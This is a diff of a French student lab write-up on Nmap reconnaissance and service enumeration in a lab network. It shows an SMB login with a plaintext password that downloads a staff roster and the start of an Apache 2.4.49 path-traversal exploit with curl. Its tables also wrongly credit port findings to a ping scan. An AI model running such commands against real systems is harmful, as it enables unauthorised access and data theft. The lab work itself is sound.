@@ -1,4 +1,4 @@
-# TP2 — Fiche de renseignement : Nmap & Reconnaissance
+# TP2  Fiche de renseignement : Nmap & Reconnaissance
 
 **Auteurs :** Munguia Coca, Gaspard
 
@@ -13,9 +13,9 @@ Commande de découverte : `sudo nmap -sn 172.21.0.0/24`
 
 | # | Hôte | Information | Méthode |
 |---|------|-------------|---------|
-| 1 | `172.21.0.10` | Port **80/tcp** ouvert — HTTP : Apache httpd 2.4.69 | `sudo nmap -sn 172.21.0.0/24` |
-| 2 | `172.21.0.11` | Port **22/tcp** ouvert — SSH : OpenSSH 8.9p1 (Ubuntu) | `sudo nmap -sn 172.21.0.0/24` |
-| 3 | `172.21.0.13` | Port **6379/tcp** ouvert — Redis | `sudo nmap -sn 172.21.0.0/24` |
+| 1 | `172.21.0.10` | Port **80/tcp** ouvert  HTTP : Apache httpd 2.4.69 | `sudo nmap -sn 172.21.0.0/24` |
+| 2 | `172.21.0.11` | Port **22/tcp** ouvert  SSH : OpenSSH 8.9p1 (Ubuntu) | `sudo nmap -sn 172.21.0.0/24` |
+| 3 | `172.21.0.13` | Port **6379/tcp** ouvert  Redis | `sudo nmap -sn 172.21.0.0/24` |
 | 4 | `172.21.0.14` | Aucun port ouvert | `sudo nmap -sn 172.21.0.0/24` |
 | 5 | `172.21.0.1` | Interface de la VM (Kali) | `sudo nmap -sn 172.21.0.0/24` |
 
@@ -25,9 +25,9 @@ Commande de découverte : `sudo nmap -sn 172.22.0.0/24`
 
 | # | Hôte | Information | Méthode |
 |---|------|-------------|---------|
-| 1 | `172.22.0.12` | Port **3306/tcp** ouvert — MySQL 8.0.43 | `sudo nmap -sn 172.22.0.0/24` |
-| 2 | `172.22.0.13` | Ports **139/tcp** et **445/tcp** ouverts — NetBIOS-SSN / Samba 4 | `sudo nmap -sn 172.22.0.0/24` |
-| 3 | `172.22.0.14` | Port **161/udp** ouvert — SNMP | `sudo nmap -sn 172.22.0.0/24` |
+| 1 | `172.22.0.12` | Port **3306/tcp** ouvert  MySQL 8.0.43 | `sudo nmap -sn 172.22.0.0/24` |
+| 2 | `172.22.0.13` | Ports **139/tcp** et **445/tcp** ouverts  NetBIOS-SSN / Samba 4 | `sudo nmap -sn 172.22.0.0/24` |
+| 3 | `172.22.0.14` | Port **161/udp** ouvert  SNMP | `sudo nmap -sn 172.22.0.0/24` |
 | 4 | `172.22.0.1` | Interface de la VM (Kali) | `sudo nmap -sn 172.22.0.0/24` |
 
 ### Scans approfondis et scripts NSE
@@ -65,9 +65,9 @@ nmap -sT -p22,80 172.21.0.11
 
 ---
 
-## Mission 2 — Énumération des services
+## Mission 2  Énumération des services
 
-### 1.1 — Partage de fichiers SMB (`172.22.0.13`)
+### 1.1  Partage de fichiers SMB (`172.22.0.13`)
 
 **Objectif :** vérifier si des documents sont accessibles sur le serveur de partage, et lesquels.
 
@@ -99,7 +99,7 @@ smbclient //172.22.0.13/staff -U 'jdoe%Summer2024!' -c 'ls; get staff_roster.txt
 
 ---
 
-### 1.2 — Base de données MySQL (`172.22.0.12`)
+### 1.2  Base de données MySQL (`172.22.0.12`)
 
 La machine hébergeant la base de données est joignable avec un compte administrateur :
 
@@ -118,7 +118,7 @@ Une fois connecté, la base peut être parcourue librement :
 
 ---
 
-### 1.3 — Routeur Cisco `ENUM-2901` (SNMP)
+### 1.3  Routeur Cisco `ENUM-2901` (SNMP)
 
 | Information | Résultat |
 |-------------|----------|
@@ -132,11 +132,11 @@ Une fois connecté, la base peut être parcourue librement :
 
 ---
 
-## Mission 3 — Une version, une CVE, une preuve
+## Mission 3  Une version, une CVE, une preuve
 
 **Objectif :** identifier une version vulnérable d'Apache exposée dans le laboratoire, trouver la faille associée et en apporter la preuve.
  
-### Étape 1 — Identification de la version
+### Étape 1  Identification de la version
  
 ```bash
 curl -sS -I http://127.0.0.1:8080/
@@ -144,7 +144,7 @@ curl -sS -I http://127.0.0.1:8080/
  
 Le résultat des en-têtes HTTP révèle la version du serveur : **Apache 2.4.49**.
  
-### Étape 2 — Recherche de vulnérabilités connues
+### Étape 2  Recherche de vulnérabilités connues
  
 ```bash
 searchsploit apache 2.4.49
@@ -152,7 +152,7 @@ searchsploit apache 2.4.49
  
 Cette version est associée à une faille critique connue, exploitable via un *path traversal*.
  
-### Étape 3 — Preuve d'exploitation
+### Étape 3  Preuve d'exploitation
  
 ```bash
 curl -sS --path-as-is \
